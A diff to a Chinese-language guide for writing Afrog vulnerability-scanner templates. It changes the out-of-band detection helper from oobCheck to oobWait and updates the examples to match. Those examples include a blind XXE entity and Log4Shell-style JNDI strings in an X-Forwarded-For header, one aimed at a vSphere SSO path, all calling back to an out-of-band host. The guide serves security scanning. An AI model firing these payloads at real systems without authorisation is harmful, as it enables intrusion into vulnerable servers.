@@ -555,7 +555,7 @@ expression: (response.status == 200 && response.body.bcontains(b"SUCCESS")) || (
 
 ### 内置函数与使用限制
 依据源码与官方约定：
-- 常用函数：`randomLowercase`, `randomInt`, `base64`, `base64Decode`, `urlencode`, `urldecode`, `md5`, `hexdecode`, `toUpper`, `toLower`, `substr`, `replaceAll`, `printable`, `faviconHash`, `versionCompare`, `ysoserial`, `aesCBC`, `repeat`, `decimal`, `length`, `trim`, `bcount`, `rcount`, `timestamp_second`, `year`, `shortyear`, `month`, `day`, `oobCheck`, `wait`, `jndi`, `sleep`
+- 常用函数：`randomLowercase`, `randomInt`, `base64`, `base64Decode`, `urlencode`, `urldecode`, `md5`, `hexdecode`, `toUpper`, `toLower`, `substr`, `replaceAll`, `printable`, `faviconHash`, `versionCompare`, `ysoserial`, `aesCBC`, `repeat`, `decimal`, `length`, `trim`, `bcount`, `rcount`, `timestamp_second`, `year`, `shortyear`, `month`, `day`, `oobWait`, `wait`, `jndi`, `sleep`
 
 #### 日期与时间（无参调用）
 - `year()`：返回 4 位年份（例如 `2026`）
@@ -724,6 +724,11 @@ expression: step1() && step2()
 ### OOB 盲注与外带检测
 Afrog 支持 OOB（Out-of-Band）交互检测，常用于 DNS/HTTP 外带验证。
 
+建议：
+- 在请求中使用 `{{oob.DNS}}` / `{{oob.HTTP}}` 触发回连；无需在 `set:` 里初始化 `oob`
+- 在 `expression` 中使用 `oobWait(oob, protocol, timeout)` 等待命中，并尽量与“触发成功”的条件组合，例如 `response.status == 200 && oobWait(oob, oob.ProtocolHTTP, 3)`
+- 超时建议：HTTP 通常用 `3`；DNS 通常用 `5`；若回连可能异步触发，可逐步提高到 `8~15`
+
 实际应用示例（DNS OOB）：
 ```yaml
 id: blind-xxe-oob
@@ -731,10 +736,6 @@ info:
   name: 盲 XXE OOB 检测
   author: your-name
   severity: high
-
-set:
-  oob: oob()
-  oobDNS: oob.DNS
 
 rules:
   r0:
@@ -746,11 +747,11 @@ rules:
       body: |
         <?xml version="1.0" encoding="UTF-8"?>
         <!DOCTYPE root [
-          <!ENTITY % remote SYSTEM "http://{{oobDNS}}">
+          <!ENTITY % remote SYSTEM "http://{{oob.DNS}}">
           %remote;
         ]>
         <root>test</root>
-    expression: oobCheck(oob, oob.ProtocolDNS, 3)
+    expression: oobWait(oob, oob.ProtocolDNS, 5)
 
 expression: r0()
 ```
@@ -763,18 +764,14 @@ info:
   author: your-name
   severity: critical
 
-set:
-  oob: oob()
-  oobDNS: oob.DNS
-
 rules:
   r0:
     request:
       method: GET
       path: /
       headers:
-        X-Forwarded-For: "${jndi:ldap://{{oobDNS}}}"
-    expression: oobCheck(oob, oob.ProtocolDNS, 3)
+        X-Forwarded-For: "${jndi:ldap://{{oob.DNS}}}"
+    expression: oobWait(oob, oob.ProtocolDNS, 5)
 
 expression: r0()
 ```
@@ -1042,18 +1039,14 @@ info:
   author: your-name
   severity: critical
 
-set:
-  oob: oob()
-  oobDNS: oob.DNS
-
 rules:
   r0:
     request:
       method: GET
       path: /websso/SAML2/SSO/vsphere.local?SAMLRequest=
       headers:
-        X-Forwarded-For: "${jndi:ldap://{{oobDNS}}}"
-    expression: oobCheck(oob, oob.ProtocolDNS, 3)
+        X-Forwarded-For: "${jndi:ldap://{{oob.DNS}}}"
+    expression: oobWait(oob, oob.ProtocolDNS, 5)
 
 expression: r0()
 ```
@@ -1075,7 +1068,7 @@ expression: r0()
 ### 内置函数清单（常用）
 - 编码与转换：`base64`, `base64Decode`, `urlencode`, `urldecode`, `md5`, `hexdecode`, `toUpper`, `toLower`, `substr`, `replaceAll`, `printable`, `faviconHash`, `decimal`, `length`
 - 随机与时间：`randomLowercase`, `randomInt`, `timestamp_second`, `year`, `shortyear`, `month`, `day`, `sleep`, `wait`, `repeat`
-- 安全与协议：`versionCompare`, `ysoserial`, `aesCBC`, `jndi`, `oobCheck`
+- 安全与协议：`versionCompare`, `ysoserial`, `aesCBC`, `jndi`, `oobWait`
 
 日期/时间函数当前均为无参调用：`year()`, `shortyear()`, `month()`, `day()`, `timestamp_second()`。
 
@@ -1091,7 +1084,7 @@ expression: r0()
   expression: response.headers["server"] != "" && response.headers["server"].icontains("server")
   ```
 - OOB 交互：
-  - `oob()`, `oob.DNS`, `oob.HTTP`, `oobCheck(oob, protocol, timeout)` 的组合
+  - `{{oob.DNS}}`, `{{oob.HTTP}}`, `oobWait(oob, protocol, timeout)` 的组合
 - 正则转义：
   - 在 YAML 字符串中需双反斜杠 `\\` 表示单个反斜杠
 - 与官方一致的术语：
